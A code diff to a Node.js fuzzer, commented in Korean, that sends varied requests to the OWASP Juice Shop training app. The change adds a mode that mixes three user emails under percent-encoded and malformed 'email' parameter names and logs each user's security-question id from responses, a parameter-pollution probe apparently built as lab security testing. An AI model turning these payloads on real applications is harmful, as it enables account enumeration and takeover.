@@ -1,7 +1,7 @@
 // 같은 조회를 다르게 쓴 요청을 만들어 Juice Shop에 보내고, 가입된 이메일로 알아듣고 답한 것만 출력한다. 실행 방법은 README.md에 있다.
 const net = require("net");
 
-const [seedText, countText] = process.argv.slice(2);
+const [seedText, countText, mode] = process.argv.slice(2);
 let seed = Number(seedText);
 const count = Number(countText);
 
@@ -58,9 +58,23 @@ function path() {
   return pick(HOSTS) + pick(SLASHES) + segments.join(pick(SLASHES)) + pick(ENDS);
 }
 
+// several: 이메일 셋을 늘 같은 순서로 쓰고 이름만 바꾼다. 앱은 그 가운데 email로 읽은 것 하나만 조회한다.
+const PEOPLE = ["admin%40juice-sh.op", "jim%40juice-sh.op", "bender%40juice-sh.op"];
+const REAL = ["email", "email[]", "[email]", "%65mail"];
+const FAKE = ["%65mail", "%65mail[]", "[%65mail]", "e%6dail[0]", "email"];
+const TAIL = ["%ff", "%zz", "%", "%+1", "%-1", "%5D=%00", "%C3%A9", "=x%5D", ".", "x", "%00"];
+// prettier-ignore
+const FRONTS = ["", "", "", "", "/", "http://", "http://a.b", "http:///\\x", "x:///\\u@h", "/\\u@h", "//\\u@h", "https:///\\"];
+
+function severalPeople() {
+  const names = PEOPLE.map(() => (oneIn(3) ? pick(REAL) : pick(FAKE) + pick(TAIL)));
+  const pairs = PEOPLE.map((person, i) => names[i] + "=" + person);
+  return `GET ${pick(FRONTS)}/${SEGMENTS.join("/")}?${pairs.join("&")}${oneIn(4) ? "#" : ""}`;
+}
+
 const requests = new Set();
 while (requests.size < count) {
-  const request = (oneIn(7) ? "HEAD " : "GET ") + path() + "?" + query();
+  const request = mode === "several" ? severalPeople() : (oneIn(7) ? "HEAD " : "GET ") + path() + "?" + query();
   requests.add(request);
 }
 
@@ -95,7 +109,10 @@ async function main() {
         const request = left.pop();
         const response = await send(request);
         if (!response) unanswered++;
-        if (understood(request, response)) console.log(request);
+        if (!understood(request, response)) continue;
+        // 사람마다 질문의 번호가 다르다.
+        const question = mode === "several" ? /"question":\{"id":(\d+)/.exec(response)[1] + " " : "";
+        console.log(question + request);
       }
     }),
   );
